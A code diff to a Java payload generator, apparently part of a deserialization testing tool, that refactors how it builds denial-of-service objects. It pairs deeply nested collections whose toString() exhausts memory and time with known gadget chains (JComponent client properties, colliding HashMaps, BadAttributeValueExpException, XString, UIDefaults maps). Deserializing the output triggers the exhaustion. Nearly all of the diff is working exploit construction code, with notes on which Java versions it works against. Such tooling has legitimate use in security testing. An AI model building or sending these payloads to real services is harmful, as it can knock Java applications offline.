@@ -23,35 +23,40 @@ import java.util.concurrent.ConcurrentHashMap;
  * which returns a string that holds the text of every path, so the computation consumes
  * memory as well as time (it is resource-monotonic).
  *
- * A trampoline is a class whose deserialization reaches the top node's toString(). Each one
- * reaches it its own way, so the trampolines are objects behind {@link Trampoline} rather than
- * one switch. Three properties distinguish them:
+ * A trampoline reaches the top node's toString() during deserialization. The known chains split
+ * into two parts, exposed as two parameters so that their combinations are covered:
  *
- * - whether toString() is reached directly from a readObject, or through an equality test (a
- *   runtime need not have a readObject that converts an element to a string directly);
- * - whether the equality test hashes the top node first, so that a node whose hashCode() is
- *   child-recursive runs the computation of SerialDOS before the string conversion
- *   ({@link Trampoline#hashesNode()}); a node that keeps the identity hash code of Object, such
- *   as ArrayDeque, avoids it;
- * - whether the trampoline reaches toString() while it is being written as well, so that the
- *   top node has to be written through a placeholder ({@link Trampoline#placeholderAtWrite()}).
+ * - `trampoline`: the deserialization callback that invokes the comparison (or, for `badattribute`,
+ *   the conversion directly). `jcomponent` compares by equals() without hashing; the hash tables
+ *   compare two colliding maps and hash the top node first; `badattribute` converts directly.
+ * - `stringifier`: how the comparison reaches toString(). `xstring` and `xstringforfsb` are objects
+ *   whose equals() converts the other object; `uidefaults` is a map whose get() converts an absent
+ *   key. `badattribute` ignores the stringifier.
+ *
+ * The classes follow the GadgetBuilder catalog of toString trampolines and equality trampolines.
  */
 final class Pufferfish implements Technique {
     static final String[] NODES = {
         "arraydeque", "arraylist", "linkedlist", "vector", "copyonwritearraylist", "hashset", "linkedhashset"};
     static final String[] MARKERS = {"all", "needed"};
 
-    /** The equality test that converts an object to a string: XString.equals(obj) of java.xml. */
     static final String XSTRING = "com.sun.org.apache.xpath.internal.objects.XString";
+    static final String XSTRINGFORFSB = "com.sun.org.apache.xpath.internal.objects.XStringForFSB";
+    static final String TEXTMAP = "javax.swing.UIDefaults$TextAndMnemonicHashMap";
 
-    /** The trampolines, in the order they are offered as the `trampoline` parameter. */
+    /** The trampolines (deserialization triggers), in the order they are offered. */
     static final List<Trampoline> TRAMPOLINES = Arrays.asList(
             new JComponentTrampoline(),
-            new MapEqualsTrampoline("hashmap"),
-            new MapEqualsTrampoline("hashtable"),
-            new MapEqualsTrampoline("concurrenthashmap"),
-            new BadAttributeTrampoline(),
-            new UIDefaultsTrampoline());
+            new MapTrampoline("hashmap"),
+            new MapTrampoline("hashtable"),
+            new MapTrampoline("concurrenthashmap"),
+            new BadAttributeTrampoline());
+
+    /** The stringifiers (how a comparison reaches toString), in the order they are offered. */
+    static final List<Stringifier> STRINGIFIERS = Arrays.asList(
+            new XStringStringifier("xstring", XSTRING),
+            new XStringStringifier("xstringforfsb", XSTRINGFORFSB),
+            new UIDefaultsStringifier());
 
     @Override
     public String id() {
@@ -70,29 +75,17 @@ final class Pufferfish implements Technique {
 
     @Override
     public List<Param> params() {
-        List<String> names = new ArrayList<String>();
-        StringBuilder describe = new StringBuilder();
-        for (Trampoline t : TRAMPOLINES) {
-            names.add(t.name());
-            if (describe.length() > 0) describe.append("; ");
-            describe.append(t.name()).append(": ").append(t.describe());
-        }
         return Arrays.asList(
                 Param.integer("depth", 40, 1, 10000, "Number of levels of nodes"),
                 Param.integer("width", 2, 2, 64, "Number of nodes per level; each contains all nodes of the next level"),
                 Param.choice("node", "arraydeque", NODES, "Collection class of the nodes"),
-                Param.choice("trampoline", "jcomponent", names.toArray(new String[0]),
-                        "Class whose readObject reaches the top node's toString(). " + describe),
+                Param.choice("trampoline", "jcomponent", names(TRAMPOLINES),
+                        "Deserialization callback that reaches the top node's toString(). " + describe(TRAMPOLINES)),
+                Param.choice("stringifier", "xstring", names(STRINGIFIERS),
+                        "How the comparison reaches toString() (ignored by badattribute). " + describe(STRINGIFIERS)),
                 Param.choice("marker", "all", MARKERS,
                         "all: a string in every node but the first of each level; needed: only in nodes whose"
                                 + " parents are sets, which would otherwise keep one of the equal nodes"));
-    }
-
-    static Trampoline trampoline(String name) {
-        for (Trampoline t : TRAMPOLINES) {
-            if (t.name().equals(name)) return t;
-        }
-        throw new IllegalArgumentException(name);
     }
 
     @Override
@@ -101,7 +94,8 @@ final class Pufferfish implements Technique {
         long depth = (Long) params.get("depth");
         int width = ((Long) params.get("width")).intValue();
         String node = (String) params.get("node");
-        Trampoline trampoline = trampoline((String) params.get("trampoline"));
+        Trampoline trampoline = find(TRAMPOLINES, (String) params.get("trampoline"));
+        Stringifier stringifier = find(STRINGIFIERS, (String) params.get("stringifier"));
         boolean allMarkers = params.get("marker").equals("all");
 
         // The top node is the object whose toString() the trampoline reaches. It is built empty,
@@ -111,7 +105,7 @@ final class Pufferfish implements Technique {
         // A trampoline that reaches toString() while it is written holds a placeholder in place of
         // the top node, and the stream writes the top node in its place (replaceObject below).
         final Collection placeholder = trampoline.placeholderAtWrite() ? newNode(node) : top;
-        Object root = trampoline.build(placeholder);
+        Object root = trampoline.build(placeholder, stringifier);
 
         List<Collection> parents = Collections.singletonList(top);
         for (long level = 0; level < depth; level++) {
@@ -149,227 +143,77 @@ final class Pufferfish implements Technique {
         return SerialDos.newNode(kind);
     }
 
+    // ---- helpers over the catalog lists -------------------------------------------------------
+
+    static String[] names(List<? extends Named> items) {
+        String[] out = new String[items.size()];
+        for (int i = 0; i < out.length; i++) out[i] = items.get(i).name();
+        return out;
+    }
+
+    static String describe(List<? extends Named> items) {
+        StringBuilder b = new StringBuilder();
+        for (Named n : items) {
+            if (b.length() > 0) b.append("; ");
+            b.append(n.name()).append(": ").append(n.describe());
+        }
+        return b.toString();
+    }
+
+    static <T extends Named> T find(List<T> items, String name) {
+        for (T t : items) {
+            if (t.name().equals(name)) return t;
+        }
+        throw new IllegalArgumentException(name);
+    }
+
+    interface Named {
+        String name();
+
+        String describe();
+    }
+
+    // ---- reflection helpers -------------------------------------------------------------------
+
     /** An XString of the java.xml module; the jar's manifest exports its package (Add-Exports). */
     static Object newXString() throws Exception {
         return Class.forName(XSTRING).getConstructor(String.class).newInstance("");
     }
 
     /**
-     * A class whose deserialization reaches the top node's toString(). Built around the top node
-     * (or a placeholder for it), it returns the root object to serialize.
+     * An XStringForFSB with its string cache set directly. It has no constructor that takes a
+     * string, so it is allocated without a constructor and its `m_strCache` field is set (the
+     * manifest opens the java.xml package). Its equals() returns `str().equals(obj.toString())`.
      */
-    interface Trampoline {
-        String name();
-
-        /** One line for the `trampoline` parameter's description. */
-        String describe();
-
-        /**
-         * Whether deserialization hashes the top node before reaching toString(). When it does, a
-         * node whose hashCode() is child-recursive runs the computation of SerialDOS first.
-         */
-        boolean hashesNode();
-
-        /**
-         * Whether the trampoline reaches toString() while it is written too, so the top node must
-         * be written through a placeholder and substituted on the stream.
-         */
-        boolean placeholderAtWrite();
-
-        /**
-         * Build the root object. `top` is placed where the top node goes: the top node itself, or
-         * (when {@link #placeholderAtWrite()}) a placeholder that the stream substitutes.
-         */
-        Object build(Collection top) throws Exception;
+    static Object newXStringForFSB() throws Exception {
+        Class<?> c = Class.forName(XSTRINGFORFSB);
+        Object x = allocateWithoutConstructor(c);
+        Field cache = c.getDeclaredField("m_strCache");
+        cache.setAccessible(true);
+        cache.set(x, "");
+        return x;
     }
 
-    /**
-     * jcomponent: JComponent.readObject puts its client properties into a javax.swing.ArrayTable,
-     * which, while it holds fewer than eight keys, compares a new key with the earlier keys by
-     * equals() alone, without hashing them. An XString client property compares the top node with
-     * its toString(). JComponent.writeObject looks the properties up the same way, so the top node
-     * is written through a placeholder. Any node works, including one with a child-recursive
-     * hashCode(), because no hash code is computed.
-     */
-    static final class JComponentTrampoline implements Trampoline {
-        @Override
-        public String name() {
-            return "jcomponent";
-        }
-
-        @Override
-        public String describe() {
-            return "compares by equals() alone, so any node works";
-        }
-
-        @Override
-        public boolean hashesNode() {
-            return false;
-        }
-
-        @Override
-        public boolean placeholderAtWrite() {
-            return true;
-        }
-
-        @Override
-        public Object build(Collection top) throws Exception {
-            javax.swing.JPanel panel = new javax.swing.JPanel();
-            panel.putClientProperty(newXString(), "1");
-            panel.putClientProperty(top, "2");
-            return panel;
-        }
+    /** A UIDefaults$TextAndMnemonicHashMap with one entry (the manifest opens the java.desktop package). */
+    @SuppressWarnings({"rawtypes", "unchecked"})
+    static Map newTextMap() throws Exception {
+        Class<?> c = Class.forName(TEXTMAP);
+        Constructor<?> ctor = c.getDeclaredConstructor();
+        ctor.setAccessible(true);
+        Map m = (Map) ctor.newInstance();
+        m.put("x", "y");
+        return m;
     }
 
-    /**
-     * hashmap, hashtable, concurrenthashmap: the trampoline is a hash table that holds two maps
-     * whose hash codes collide ("yy" and "zZ" have the same hash code), so rebuilding it compares
-     * them with AbstractMap.equals, which compares their values. One value is an XString and the
-     * matching value is the top node, so the comparison calls XString.equals(top), which calls
-     * top.toString(). Computing the hash codes of the two maps hashes the top node first, so a
-     * node whose hashCode() is child-recursive runs the computation of SerialDOS before the string
-     * conversion; ArrayDeque, whose hashCode() is the identity hash code of Object, avoids it.
-     */
-    static final class MapEqualsTrampoline implements Trampoline {
-        private final String kind;
-
-        MapEqualsTrampoline(String kind) {
-            this.kind = kind;
-        }
-
-        @Override
-        public String name() {
-            return kind;
-        }
-
-        @Override
-        public String describe() {
-            return "hashes the top node first";
-        }
-
-        @Override
-        public boolean hashesNode() {
-            return true;
-        }
-
-        @Override
-        public boolean placeholderAtWrite() {
-            return false;
-        }
-
-        @Override
-        @SuppressWarnings({"rawtypes", "unchecked"})
-        public Object build(Collection top) throws Exception {
-            Object xstring = newXString();
-            HashMap receiver = new HashMap();
-            receiver.put("yy", xstring);
-            receiver.put("zZ", top);
-            HashMap other = new HashMap();
-            other.put("yy", top);
-            other.put("zZ", xstring);
-            return collide(kind, receiver, other);
-        }
-    }
-
-    /**
-     * badattribute: BadAttributeValueExpException.readObject calls val.toString() on a non-string
-     * val when no security manager is set, which reaches the top node's toString() directly,
-     * without an equality test and without hashing the node. The public constructor converts its
-     * argument to a string, so the top node is set into the val field after construction. JDK-8019292
-     * replaced the toString() call with an identity-hash string; on a runtime with that fix (Java 17
-     * and later in testing) deserialization doesn't reach toString(), and the payload completes.
-     */
-    static final class BadAttributeTrampoline implements Trampoline {
-        @Override
-        public String name() {
-            return "badattribute";
-        }
-
-        @Override
-        public String describe() {
-            return "reaches toString() directly, only on a runtime without the JDK-8019292 fix (Java 8, 11)";
-        }
-
-        @Override
-        public boolean hashesNode() {
-            return false;
-        }
-
-        @Override
-        public boolean placeholderAtWrite() {
-            return false;
-        }
-
-        @Override
-        public Object build(Collection top) throws Exception {
-            Class<?> c = Class.forName("javax.management.BadAttributeValueExpException");
-            Field val = c.getDeclaredField("val");
-            val.setAccessible(true);
-            if (!val.getType().isAssignableFrom(top.getClass())) {
-                // JDK-8019292 changed val to a String and removed the toString() call; the node
-                // can't be set, and deserialization wouldn't reach toString() anyway.
-                throw new Main.Failure(Main.EXIT_USAGE,
-                        "trampoline badattribute needs a runtime where BadAttributeValueExpException.val is"
-                                + " Object (before the JDK-8019292 fix, such as Java 8 or 11); this runtime"
-                                + " declares it as " + val.getType().getName());
-            }
-            Object exception = c.getConstructor(Object.class).newInstance((Object) null);
-            val.set(exception, top);
-            return exception;
-        }
-    }
-
-    /**
-     * uidefaults: javax.swing.UIDefaults$TextAndMnemonicHashMap.get(key) calls key.toString() when
-     * the key is absent, which reaches the top node's toString(). A map that holds the top node as
-     * a key is compared with the TextAndMnemonicHashMap by AbstractMap.equals, which calls
-     * get(topNode) on it. The comparison is reached through the same colliding-map pair as the hash
-     * tables, so the lookup hashes the top node first, and ArrayDeque avoids the computation of
-     * SerialDOS as there.
-     */
-    static final class UIDefaultsTrampoline implements Trampoline {
-        @Override
-        public String name() {
-            return "uidefaults";
-        }
-
-        @Override
-        public String describe() {
-            return "stringifies the top node as a missing map key; hashes it first";
-        }
-
-        @Override
-        public boolean hashesNode() {
-            return true;
-        }
-
-        @Override
-        public boolean placeholderAtWrite() {
-            return false;
-        }
-
-        @Override
-        @SuppressWarnings({"rawtypes", "unchecked"})
-        public Object build(Collection top) throws Exception {
-            Class<?> c = Class.forName("javax.swing.UIDefaults$TextAndMnemonicHashMap");
-            Constructor<?> ctor = c.getDeclaredConstructor();
-            ctor.setAccessible(true);
-            Map textMap = (Map) ctor.newInstance();
-            textMap.put("x", "y");
-
-            Map mapWithNode = new HashMap();
-            mapWithNode.put(top, "v");
-
-            HashMap receiver = new HashMap();
-            receiver.put("yy", mapWithNode);
-            receiver.put("zZ", textMap);
-            HashMap other = new HashMap();
-            other.put("yy", textMap);
-            other.put("zZ", mapWithNode);
-            // mapWithNode.equals(textMap) iterates mapWithNode (the top node is its key) and calls
-            // textMap.get(topNode); the HashMap container makes the added map the receiver.
-            return collide("hashmap", receiver, other);
-        }
+    /** Allocate an instance without running a constructor, through the stable jdk.unsupported API. */
+    static Object allocateWithoutConstructor(Class<?> c) throws Exception {
+        Class<?> rf = Class.forName("sun.reflect.ReflectionFactory");
+        Object factory = rf.getMethod("getReflectionFactory").invoke(null);
+        Constructor<?> objectCtor = Object.class.getDeclaredConstructor();
+        Constructor<?> ctor = (Constructor<?>) rf
+                .getMethod("newConstructorForSerialization", Class.class, Constructor.class)
+                .invoke(factory, c, objectCtor);
+        return ctor.newInstance();
     }
 
     /**
@@ -389,5 +233,207 @@ final class Pufferfish implements Technique {
         table.put(existingIsReceiver ? receiver : other, "1");
         table.put(existingIsReceiver ? other : receiver, "2");
         return table;
+    }
+
+    // ---- stringifiers -------------------------------------------------------------------------
+
+    /**
+     * A way for a comparison to reach the top node's toString(). It returns the pair of objects the
+     * trampoline compares: comparing `pair[0].equals(pair[1])` reaches the node's toString().
+     */
+    interface Stringifier extends Named {
+        /** Whether reaching toString() hashes the node (so a child-recursive hashCode() runs SerialDOS). */
+        boolean hashesNode();
+
+        Object[] pair(Collection node) throws Exception;
+    }
+
+    /** `xstring` and `xstringforfsb`: an object whose equals() converts the other object to a string. */
+    static final class XStringStringifier implements Stringifier {
+        private final String kind;
+        private final String className;
+
+        XStringStringifier(String kind, String className) {
+            this.kind = kind;
+            this.className = className;
+        }
+
+        @Override
+        public String name() {
+            return kind;
+        }
+
+        @Override
+        public String describe() {
+            return "`" + className + "`.equals() calls the node's toString()";
+        }
+
+        @Override
+        public boolean hashesNode() {
+            return false;
+        }
+
+        @Override
+        public Object[] pair(Collection node) throws Exception {
+            Object comparer = className.equals(XSTRING) ? newXString() : newXStringForFSB();
+            return new Object[] {comparer, node};
+        }
+    }
+
+    /**
+     * `uidefaults`: the node is a key in a plain map, compared against a TextAndMnemonicHashMap,
+     * whose get() calls the key's toString() when the key is absent. The lookup hashes the node.
+     */
+    static final class UIDefaultsStringifier implements Stringifier {
+        @Override
+        public String name() {
+            return "uidefaults";
+        }
+
+        @Override
+        public String describe() {
+            return "UIDefaults$TextAndMnemonicHashMap.get() stringifies the node as an absent key";
+        }
+
+        @Override
+        public boolean hashesNode() {
+            return true;
+        }
+
+        @Override
+        @SuppressWarnings({"rawtypes", "unchecked"})
+        public Object[] pair(Collection node) throws Exception {
+            Map mapWithNode = new HashMap();
+            mapWithNode.put(node, "v");
+            return new Object[] {mapWithNode, newTextMap()};
+        }
+    }
+
+    // ---- trampolines --------------------------------------------------------------------------
+
+    /** A deserialization trigger that reaches the top node's toString(), through a stringifier or directly. */
+    interface Trampoline extends Named {
+        /** Whether the trampoline reaches toString() while it is written, so the node needs a placeholder. */
+        boolean placeholderAtWrite();
+
+        /** Build the root object around the top node (or its placeholder). */
+        Object build(Collection top, Stringifier stringifier) throws Exception;
+    }
+
+    /**
+     * jcomponent: JComponent stores its client properties in a javax.swing.ArrayTable, which,
+     * while it holds fewer than eight keys, compares a new key with the keys already present by
+     * equals() alone, without hashing them. Two client properties are the pair, so no hash code is
+     * computed by the table (though `uidefaults` hashes the node in its own get()). JComponent's
+     * writeObject looks the properties up the same way, so the node is written through a placeholder.
+     */
+    static final class JComponentTrampoline implements Trampoline {
+        @Override
+        public String name() {
+            return "jcomponent";
+        }
+
+        @Override
+        public String describe() {
+            return "ArrayTable.equals(), without hashing";
+        }
+
+        @Override
+        public boolean placeholderAtWrite() {
+            return true;
+        }
+
+        @Override
+        public Object build(Collection top, Stringifier stringifier) throws Exception {
+            Object[] pair = stringifier.pair(top);
+            javax.swing.JPanel panel = new javax.swing.JPanel();
+            panel.putClientProperty(pair[0], "1");
+            panel.putClientProperty(pair[1], "2");
+            return panel;
+        }
+    }
+
+    /**
+     * hashmap, hashtable, concurrenthashmap: the trampoline is a hash table that holds two maps
+     * whose hash codes collide ("yy" and "zZ" have the same hash code), so rebuilding it compares
+     * them with AbstractMap.equals. The comparison reaches the stringifier's pair. Rebuilding the
+     * outer map hashes the two inner maps, whose hash codes include the top node's hash code, so a
+     * node with a child-recursive hashCode() runs SerialDOS first; ArrayDeque avoids it.
+     */
+    static final class MapTrampoline implements Trampoline {
+        private final String kind;
+
+        MapTrampoline(String kind) {
+            this.kind = kind;
+        }
+
+        @Override
+        public String name() {
+            return kind;
+        }
+
+        @Override
+        public String describe() {
+            return "two colliding maps compared by AbstractMap.equals; hashes the node first";
+        }
+
+        @Override
+        public boolean placeholderAtWrite() {
+            return false;
+        }
+
+        @Override
+        @SuppressWarnings({"rawtypes", "unchecked"})
+        public Object build(Collection top, Stringifier stringifier) throws Exception {
+            Object[] pair = stringifier.pair(top);
+            HashMap receiver = new HashMap();
+            receiver.put("yy", pair[0]);
+            receiver.put("zZ", pair[1]);
+            HashMap other = new HashMap();
+            other.put("yy", pair[1]);
+            other.put("zZ", pair[0]);
+            return collide(kind, receiver, other);
+        }
+    }
+
+    /**
+     * badattribute: BadAttributeValueExpException.readObject calls val.toString() on a non-string
+     * val when no security manager is set, which reaches the top node's toString() directly, without
+     * an equality test and without hashing the node. The public constructor converts its argument to
+     * a string, so the top node is set into the val field after construction. JDK-8019292 replaced the
+     * toString() call with an identity-hash string; on a runtime with that fix (Java 17 and later in
+     * testing) val is declared as a String and this trampoline is a usage error.
+     */
+    static final class BadAttributeTrampoline implements Trampoline {
+        @Override
+        public String name() {
+            return "badattribute";
+        }
+
+        @Override
+        public String describe() {
+            return "reaches toString() directly, only on a runtime without the JDK-8019292 fix (Java 8, 11)";
+        }
+
+        @Override
+        public boolean placeholderAtWrite() {
+            return false;
+        }
+
+        @Override
+        public Object build(Collection top, Stringifier stringifier) throws Exception {
+            Class<?> c = Class.forName("javax.management.BadAttributeValueExpException");
+            Field val = c.getDeclaredField("val");
+            val.setAccessible(true);
+            if (!val.getType().isAssignableFrom(top.getClass())) {
+                throw new Main.Failure(Main.EXIT_USAGE,
+                        "trampoline badattribute needs a runtime where BadAttributeValueExpException.val is"
+                                + " Object (before the JDK-8019292 fix, such as Java 8 or 11); this runtime"
+                                + " declares it as " + val.getType().getName());
+            }
+            Object exception = c.getConstructor(Object.class).newInstance((Object) null);
+            val.set(exception, top);
+            return exception;
+        }
     }
 }
